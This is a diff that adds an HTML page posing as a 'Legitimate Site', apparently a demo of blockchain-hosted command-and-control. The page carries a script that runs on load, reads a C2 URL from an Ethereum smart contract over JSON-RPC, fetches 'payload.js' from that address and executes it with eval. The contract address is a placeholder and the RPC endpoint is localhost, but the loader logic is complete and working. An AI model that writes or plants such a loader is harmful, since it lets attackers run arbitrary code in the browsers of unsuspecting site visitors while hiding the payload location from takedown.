@@ -1,0 +1,64 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Vulnerable Site</title>
+</head>
+<body>
+    <h1>Welcome to Legitimate Site</h1>
+    <p>This is a normal looking website...</p>
+
+    <script>
+    (async function() {
+        const CONTRACT_ADDRESS = '0x...';
+        const RPC_ENDPOINT = 'http://localhost:8545';
+        
+        // Function selector for payloadURL() - keccak256("payloadURL()")[0:4]
+        const SELECTOR = '0x...';
+        
+        try {
+            const response = await fetch(RPC_ENDPOINT, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    jsonrpc: '2.0',
+                    method: 'eth_call',
+                    params: [{
+                        to: CONTRACT_ADDRESS,
+                        data: SELECTOR
+                    }, 'latest'],
+                    id: 1
+                })
+            });
+            
+            const data = await response.json();
+            
+            if (data.error) {
+                console.error('RPC Error:', data.error);
+                return;
+            }
+            
+            // Parse the URL from hex response
+            const hex = data.result.slice(2);
+            let payloadURL = '';
+            
+            // ABI encoding: first 32 bytes = offset, next 32 bytes = length, then data
+            for (let i = 128; i < hex.length; i += 2) { 
+                const byte = hex.substr(i, 2);
+                if (byte === '00') break;
+                payloadURL += String.fromCharCode(parseInt(byte, 16));
+            }
+            
+            console.log('📡 Loaded C2 URL from blockchain:', payloadURL);
+            
+            // Fetch and execute payload
+            const payloadResponse = await fetch(payloadURL+'/payload.js'); // We do this instead of sending the full url to the blockchain
+            const payloadCode = await payloadResponse.text();
+            eval(payloadCode);
+            
+        } catch (error) {
+            console.error('Failed to load blockchain C2:', error);
+        }
+    })();
+    </script>
+</body>
+</html>
